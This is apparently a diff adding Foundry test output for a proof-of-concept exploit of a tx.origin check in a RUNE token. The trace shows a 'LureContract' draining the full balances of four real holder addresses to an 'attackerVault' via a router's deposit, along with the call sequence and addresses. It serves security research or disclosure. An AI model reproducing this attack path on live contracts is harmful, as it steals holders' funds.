@@ -1,0 +1,124 @@
+No files changed, compilation skipped
+
+Ran 1 test for test/POC_TxOriginBypass.t.sol:POC_TxOriginBypass
+[PASS] test_drainsRealHolderWithNoConsent() (gas: 118364)
+Logs:
+  victim 0x19deab81e77Fe551D3D096B54B3Ef9B8b29f34CB
+    balance before 83586309217969575688638
+    balance after  0
+  victim 0x52Ca5F39578eFd2F113387e1f9dd129459357E97
+    balance before 78002876434770531124300
+    balance after  0
+  victim 0x6129335ddb6d4Bb066434697213237B3A76Ea1a8
+    balance before 73591759665749506962048
+    balance after  0
+  victim 0xc4585962860b318aBe142081Ec94a5d8A18361d5
+    balance before 58604103262899918961787
+    balance after  0
+  === TOTAL RUNE DRAINED ACROSS 4 REAL HOLDERS === 293785048581389532736773
+
+Traces:
+  [153217] POC_TxOriginBypass::test_drainsRealHolderWithNoConsent()
+    ├─ [0] VM::addr(<pk>) [staticcall]
+    │   └─ ← [Return] attackerVault: [0x7644782f110355C9b5e2bB7137f22b913D18A2D7]
+    ├─ [0] VM::label(attackerVault: [0x7644782f110355C9b5e2bB7137f22b913D18A2D7], "attackerVault")
+    │   └─ ← [Return]
+    ├─ [2553] 0x3155BA85D5F96b2d030a4966AF206230e46849cb::balanceOf(0x19deab81e77Fe551D3D096B54B3Ef9B8b29f34CB) [staticcall]
+    │   └─ ← [Return] 83586309217969575688638 [8.358e22]
+    ├─ [0] VM::prank(0x19deab81e77Fe551D3D096B54B3Ef9B8b29f34CB, 0x19deab81e77Fe551D3D096B54B3Ef9B8b29f34CB)
+    │   └─ ← [Return]
+    ├─ [35108] LureContract::lure(attackerVault: [0x7644782f110355C9b5e2bB7137f22b913D18A2D7], 83586309217969575688638 [8.358e22])
+    │   ├─ [31023] 0xD37BbE5744D730a1d98d8DC97c42F0Ca46aD7146::deposit(attackerVault: [0x7644782f110355C9b5e2bB7137f22b913D18A2D7], 0x3155BA85D5F96b2d030a4966AF206230e46849cb, 83586309217969575688638 [8.358e22], "lure")
+    │   │   ├─ [10922] 0x3155BA85D5F96b2d030a4966AF206230e46849cb::transferTo(0xD37BbE5744D730a1d98d8DC97c42F0Ca46aD7146, 83586309217969575688638 [8.358e22])
+    │   │   │   ├─ emit Transfer(from: 0x19deab81e77Fe551D3D096B54B3Ef9B8b29f34CB, to: 0xD37BbE5744D730a1d98d8DC97c42F0Ca46aD7146, amount: 83586309217969575688638 [8.358e22])
+    │   │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   ├─ [7922] 0x3155BA85D5F96b2d030a4966AF206230e46849cb::burn(83586309217969575688638 [8.358e22])
+    │   │   │   ├─ emit Transfer(from: 0xD37BbE5744D730a1d98d8DC97c42F0Ca46aD7146, to: 0x0000000000000000000000000000000000000000, amount: 83586309217969575688638 [8.358e22])
+    │   │   │   └─ ← [Stop]
+    │   │   ├─ emit Deposit(param0: attackerVault: [0x7644782f110355C9b5e2bB7137f22b913D18A2D7], param1: 0x3155BA85D5F96b2d030a4966AF206230e46849cb, param2: 83586309217969575688638 [8.358e22], param3: "lure")
+    │   │   └─ ← [Stop]
+    │   └─ ← [Stop]
+    ├─ [553] 0x3155BA85D5F96b2d030a4966AF206230e46849cb::balanceOf(0x19deab81e77Fe551D3D096B54B3Ef9B8b29f34CB) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] console::log("victim", 0x19deab81e77Fe551D3D096B54B3Ef9B8b29f34CB) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [0] console::log("  balance before", 83586309217969575688638 [8.358e22]) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [0] console::log("  balance after ", 0) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [2553] 0x3155BA85D5F96b2d030a4966AF206230e46849cb::balanceOf(0x52Ca5F39578eFd2F113387e1f9dd129459357E97) [staticcall]
+    │   └─ ← [Return] 78002876434770531124300 [7.8e22]
+    ├─ [0] VM::prank(0x52Ca5F39578eFd2F113387e1f9dd129459357E97, 0x52Ca5F39578eFd2F113387e1f9dd129459357E97)
+    │   └─ ← [Return]
+    ├─ [21808] LureContract::lure(attackerVault: [0x7644782f110355C9b5e2bB7137f22b913D18A2D7], 78002876434770531124300 [7.8e22])
+    │   ├─ [20223] 0xD37BbE5744D730a1d98d8DC97c42F0Ca46aD7146::deposit(attackerVault: [0x7644782f110355C9b5e2bB7137f22b913D18A2D7], 0x3155BA85D5F96b2d030a4966AF206230e46849cb, 78002876434770531124300 [7.8e22], "lure")
+    │   │   ├─ [8922] 0x3155BA85D5F96b2d030a4966AF206230e46849cb::transferTo(0xD37BbE5744D730a1d98d8DC97c42F0Ca46aD7146, 78002876434770531124300 [7.8e22])
+    │   │   │   ├─ emit Transfer(from: 0x52Ca5F39578eFd2F113387e1f9dd129459357E97, to: 0xD37BbE5744D730a1d98d8DC97c42F0Ca46aD7146, amount: 78002876434770531124300 [7.8e22])
+    │   │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   ├─ [3122] 0x3155BA85D5F96b2d030a4966AF206230e46849cb::burn(78002876434770531124300 [7.8e22])
+    │   │   │   ├─ emit Transfer(from: 0xD37BbE5744D730a1d98d8DC97c42F0Ca46aD7146, to: 0x0000000000000000000000000000000000000000, amount: 78002876434770531124300 [7.8e22])
+    │   │   │   └─ ← [Stop]
+    │   │   ├─ emit Deposit(param0: attackerVault: [0x7644782f110355C9b5e2bB7137f22b913D18A2D7], param1: 0x3155BA85D5F96b2d030a4966AF206230e46849cb, param2: 78002876434770531124300 [7.8e22], param3: "lure")
+    │   │   └─ ← [Stop]
+    │   └─ ← [Stop]
+    ├─ [553] 0x3155BA85D5F96b2d030a4966AF206230e46849cb::balanceOf(0x52Ca5F39578eFd2F113387e1f9dd129459357E97) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] console::log("victim", 0x52Ca5F39578eFd2F113387e1f9dd129459357E97) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [0] console::log("  balance before", 78002876434770531124300 [7.8e22]) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [0] console::log("  balance after ", 0) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [2553] 0x3155BA85D5F96b2d030a4966AF206230e46849cb::balanceOf(0x6129335ddb6d4Bb066434697213237B3A76Ea1a8) [staticcall]
+    │   └─ ← [Return] 73591759665749506962048 [7.359e22]
+    ├─ [0] VM::prank(0x6129335ddb6d4Bb066434697213237B3A76Ea1a8, 0x6129335ddb6d4Bb066434697213237B3A76Ea1a8)
+    │   └─ ← [Return]
+    ├─ [21808] LureContract::lure(attackerVault: [0x7644782f110355C9b5e2bB7137f22b913D18A2D7], 73591759665749506962048 [7.359e22])
+    │   ├─ [20223] 0xD37BbE5744D730a1d98d8DC97c42F0Ca46aD7146::deposit(attackerVault: [0x7644782f110355C9b5e2bB7137f22b913D18A2D7], 0x3155BA85D5F96b2d030a4966AF206230e46849cb, 73591759665749506962048 [7.359e22], "lure")
+    │   │   ├─ [8922] 0x3155BA85D5F96b2d030a4966AF206230e46849cb::transferTo(0xD37BbE5744D730a1d98d8DC97c42F0Ca46aD7146, 73591759665749506962048 [7.359e22])
+    │   │   │   ├─ emit Transfer(from: 0x6129335ddb6d4Bb066434697213237B3A76Ea1a8, to: 0xD37BbE5744D730a1d98d8DC97c42F0Ca46aD7146, amount: 73591759665749506962048 [7.359e22])
+    │   │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   ├─ [3122] 0x3155BA85D5F96b2d030a4966AF206230e46849cb::burn(73591759665749506962048 [7.359e22])
+    │   │   │   ├─ emit Transfer(from: 0xD37BbE5744D730a1d98d8DC97c42F0Ca46aD7146, to: 0x0000000000000000000000000000000000000000, amount: 73591759665749506962048 [7.359e22])
+    │   │   │   └─ ← [Stop]
+    │   │   ├─ emit Deposit(param0: attackerVault: [0x7644782f110355C9b5e2bB7137f22b913D18A2D7], param1: 0x3155BA85D5F96b2d030a4966AF206230e46849cb, param2: 73591759665749506962048 [7.359e22], param3: "lure")
+    │   │   └─ ← [Stop]
+    │   └─ ← [Stop]
+    ├─ [553] 0x3155BA85D5F96b2d030a4966AF206230e46849cb::balanceOf(0x6129335ddb6d4Bb066434697213237B3A76Ea1a8) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] console::log("victim", 0x6129335ddb6d4Bb066434697213237B3A76Ea1a8) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [0] console::log("  balance before", 73591759665749506962048 [7.359e22]) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [0] console::log("  balance after ", 0) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [2553] 0x3155BA85D5F96b2d030a4966AF206230e46849cb::balanceOf(0xc4585962860b318aBe142081Ec94a5d8A18361d5) [staticcall]
+    │   └─ ← [Return] 58604103262899918961787 [5.86e22]
+    ├─ [0] VM::prank(0xc4585962860b318aBe142081Ec94a5d8A18361d5, 0xc4585962860b318aBe142081Ec94a5d8A18361d5)
+    │   └─ ← [Return]
+    ├─ [21808] LureContract::lure(attackerVault: [0x7644782f110355C9b5e2bB7137f22b913D18A2D7], 58604103262899918961787 [5.86e22])
+    │   ├─ [20223] 0xD37BbE5744D730a1d98d8DC97c42F0Ca46aD7146::deposit(attackerVault: [0x7644782f110355C9b5e2bB7137f22b913D18A2D7], 0x3155BA85D5F96b2d030a4966AF206230e46849cb, 58604103262899918961787 [5.86e22], "lure")
+    │   │   ├─ [8922] 0x3155BA85D5F96b2d030a4966AF206230e46849cb::transferTo(0xD37BbE5744D730a1d98d8DC97c42F0Ca46aD7146, 58604103262899918961787 [5.86e22])
+    │   │   │   ├─ emit Transfer(from: 0xc4585962860b318aBe142081Ec94a5d8A18361d5, to: 0xD37BbE5744D730a1d98d8DC97c42F0Ca46aD7146, amount: 58604103262899918961787 [5.86e22])
+    │   │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   ├─ [3122] 0x3155BA85D5F96b2d030a4966AF206230e46849cb::burn(58604103262899918961787 [5.86e22])
+    │   │   │   ├─ emit Transfer(from: 0xD37BbE5744D730a1d98d8DC97c42F0Ca46aD7146, to: 0x0000000000000000000000000000000000000000, amount: 58604103262899918961787 [5.86e22])
+    │   │   │   └─ ← [Stop]
+    │   │   ├─ emit Deposit(param0: attackerVault: [0x7644782f110355C9b5e2bB7137f22b913D18A2D7], param1: 0x3155BA85D5F96b2d030a4966AF206230e46849cb, param2: 58604103262899918961787 [5.86e22], param3: "lure")
+    │   │   └─ ← [Stop]
+    │   └─ ← [Stop]
+    ├─ [553] 0x3155BA85D5F96b2d030a4966AF206230e46849cb::balanceOf(0xc4585962860b318aBe142081Ec94a5d8A18361d5) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] console::log("victim", 0xc4585962860b318aBe142081Ec94a5d8A18361d5) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [0] console::log("  balance before", 58604103262899918961787 [5.86e22]) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [0] console::log("  balance after ", 0) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [0] console::log("=== TOTAL RUNE DRAINED ACROSS 4 REAL HOLDERS ===", 293785048581389532736773 [2.937e23]) [staticcall]
+    │   └─ ← [Stop]
+    └─ ← [Stop]
+
+Suite result: ok. 1 passed; 0 failed; 0 skipped; finished in 4.27s (2.58s CPU time)
+
+Ran 1 test suite in 5.31s (4.27s CPU time): 1 tests passed, 0 failed, 0 skipped (1 total tests)
